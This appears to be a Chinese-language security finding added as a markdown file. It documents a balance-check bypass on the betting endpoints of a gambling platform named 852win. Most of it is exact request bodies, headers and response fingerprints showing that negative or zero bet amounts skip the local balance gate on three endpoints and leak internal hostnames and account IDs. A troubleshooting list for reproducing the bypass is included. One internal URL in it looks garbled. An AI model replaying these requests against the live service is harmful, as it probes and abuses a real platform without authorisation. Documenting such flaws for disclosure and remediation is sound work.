@@ -1,0 +1,61 @@
+# 852win（TCG LGS 同系）betCartAmountSum 符号绕过余额门 —— 单条 / batch / two_side 三写面
+
+## 前置
+- 自有会员会话：POST /wps/session/login（RSA 信封）取裸 token；Authorization 放裸值（**不加 Bearer**）
+- Header：Merchant:852hkdf1 / Language:EN / Device:web；出口 countryCode=IE（GET /wps/system/location 校验）
+- 现场取期号：GET /lgw/games/opened/numero?prizeMode=Elott → 取 gameId=307 且 isSale=true 的 numero（约 25 期/小时，禁抄历史值；实测 202611100029、202611100030）
+- /lgw 与 /wps 共用会话；本部署直接带 /wps 裸 token 即可（无需 /lgw/sessions 桥接也能到业务层）
+- 账号余额=0 是触发「本地余额门」语义的前置条件
+
+## A 正控（单条端点 /lgw/orders/betting）
+POST /lgw/orders/betting?rqts=<ms>   Content-Type: application/json
+{"gameId":307,"currentNumero":"<实时期号>","winningStop":false,"abandoning":false,"betCartAmountSum":2,"chase":false,"device":"WEB","orderType":1,"quickChase":false,"prizeModeId":3,"bettingSlipString":"5~1~1805~1~0~1~~2"}
+→ HTTP 500 / 106B / md5=331e071a96719bc0926cde327c7dac02
+  {"success":false,"errorCode":"ACS_AVAILABLE_BALANCE_NOT_ENOUGH","message":"Available balance not enough."}
+判读：slip 已解析通过，请求卡在本地 ACS 余额门。
+
+## B 绕过（同一体仅改符号）
+betCartAmountSum = -1 / -2 / 0 / "-1" / -0.01（另 sum=0 且 slip 末段=2）
+→ 全部 HTTP 500 / 222B / md5=38c51fdd53…
+  {"success":false,"errorCode":"UNKNOWN_ERROR","message":"POST http://TCG-ACSV2-01:7001/ac-service-service/resoucommand execution validations/transactions/bookTransactions_advanced/<accountId> returned a response status of 500 Internal Server Error"}
+判读：errorCode 从 ACS_AVAILABLE_BALANCE_NOT_ENOUGH 翻成 UNKNOWN_ERROR + 回显内网 URL/accountId ⇒ 本地余额门未执行，请求直发内部记账微服务。
+
+## C 横向写面 1：/lgw/orders/betting/batch（数组体）
+POST /lgw/orders/betting/batch?rqts=<ms>   Content-Type: application/json
+body = [ { …同一元素形态… "betCartAmountSum":2,"bettingSlipString":"5~1~1805~1~0~1~~2" } ]
+- sum=2  → HTTP 500 / 106B / md5=331e071a9671… / ACS_AVAILABLE_BALANCE_NOT_ENOUGH（本地门生效）
+- 同一元素仅改 sum=-1、slip 末段注额=1 → HTTP 500 / 222B / md5=38c51fdd53… / UNKNOWN_ERROR + 同一内网 URI + accountId
+判读：batch 写面同一缺陷成立（配对差分自闭合）。
+
+## D 横向写面 2：/lgw/orders/betting/two_side（独立第二轮）
+POST /lgw/orders/betting/two_side?rqts=<ms>   Content-Type: application/json（数组体）
+第二轮使用新期号 202611100030、新 rqts、device=DRAGON_WEB：
+- sum=2  → HTTP 500 / 106B / md5=331e071a9671… / ACS_AVAILABLE_BALANCE_NOT_ENOUGH
+- sum=-1 → HTTP 500 / 222B / md5=38c51fdd53… / UNKNOWN_ERROR + 同一内网 URI
+判读：two_side 亦成立。注意 two_side 按「数组元素 betCartAmountSum 累加净额」判定：net>0 拦、net≤0 放行至 ACS，顺序无关；混合符号体造不出净增（跨租户阴性口径见 kb#696）。本处单元素 -1 即净额 -1，稳定穿透。
+
+## E 同维对照（证明缺陷是 batch/two_side 特有而非全局）
+POST /lgw/crowdfunding/purchase?rqts=<ms>
+{"betQuantity":-1,"crowdfundingNum":"9999999999999","prizeModeId":3,"deviceType":"WEB"}；再发 betQuantity=0
+→ 两发逐字节相同：HTTP 500 / 79B / md5=8f92be5472… / {"success":false,"errorCode":"ILLEGAL_PARAMETER"}
+判读：crowdfunding 由独立参数门先拒（参数门先于余额门），不构成绕过；说明缺陷限定在下注 batch/two_side 写面。
+
+## F 必做：证明未记账（写前写后三读）
+GET /lgw/accounts/                → 200 / 69B {"activeFlag":1,"balance":0,"availBalance":0,...}  md5=4db1fafb65daf0dafa6dc127c69846ce
+GET /wps/v2/wallets/balance?includeAll=Y → 200 / 332B sumBalance=0，SAFE_BOX accountId=1356165620  md5=a387c06ebf10e51b476416d611866984
+GET /lgw/orders/today             → 200 / 33B {"orders":null,"orderSumTO":null}  md5=671ceeb1b04ecad87da436f16f234f6b
+写前写后逐字节相同；写响应与读面均无 orderDetailId / orderNo / orderMasterId / betOrderId / transactionId ⇒ 下游 ACS 对 amount≤0 返 500，未落记账。
+
+## 判据与定级
+- 成立：本地可用余额门只对 betCartAmountSum>0 生效（校验绕过 / business-logic）+ 未捕获下游异常回显内网主机名、端口、内部服务路径、真实资金 accountId（信息泄露）。定级 medium，不主张资金损失。
+- 唯一复测抓手：若 ACS 侧对 amount≤0 改为受理，该形态立刻变成零成本/负成本下注通道，需立即升级。
+- 与 kb#684（78hk.top 同系网关）逐点同构（106B 正控 / 222B 绕过 / 同 md5 结构 / 同变体集）⇒ 同代码多租户系统性缺陷。
+
+## 失败时的常见原因
+1) Authorization 带 Bearer → 会话不认（本族放裸 token）。
+2) 期号过期 / isSale=false → 落封盘错误，看不到余额门语义；先 GET /lgw/games/opened/numero?prizeMode=Elott 取实时值。
+3) 把 HTTP 500 当失败 → 本族以 500 + errorCode 表达业务语义；判据是 errorCode 从 ACS_AVAILABLE_BALANCE_NOT_ENOUGH 翻成 UNKNOWN_ERROR 且回显内网 URL。
+4) 不做三读回读 → 会把校验绕过错报成资金损失。
+5) 本域错误码是 errorCode 字符串，不是 #NNN 数字码。
+6) batch / two_side 必须发数组体；发单对象体会落参数绑定错误，不是绕过。
+7) /lgw 会话连续写请求后会自行失效（401 CUSTOMER_NOT_LOGIN），每批末回读前需重登，否则把会话失效误读成动账异常。
